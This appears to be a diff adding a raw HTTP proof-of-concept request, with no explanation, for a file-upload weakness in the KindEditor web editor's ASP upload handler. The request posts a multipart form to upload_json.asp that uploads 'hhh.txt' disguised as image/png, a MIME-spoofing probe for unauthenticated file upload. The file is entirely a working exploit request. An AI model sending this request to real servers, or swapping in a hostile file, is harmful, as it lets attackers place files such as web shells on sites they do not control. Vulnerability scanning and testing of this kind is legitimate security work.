@@ -1,0 +1,19 @@
+POST /c6/KindEditor1/asp/upload_json.asp?dir=file HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 336
+Content-Type: multipart/form-data; boundary=---------------------------153857212076213662067051609723
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_12_6) AppleWebKit/604.5.6 (KHTML, like Gecko) Version/11.0.3 Safari/604.5.6
+
+-----------------------------153857212076213662067051609723
+Content-Disposition: form-data; name="localUrl"
+
+
+-----------------------------153857212076213662067051609723
+Content-Disposition: form-data; name="imgFile"; filename="hhh.txt"
+Content-Type: image/png
+
+hhh
+-----------------------------153857212076213662067051609723--
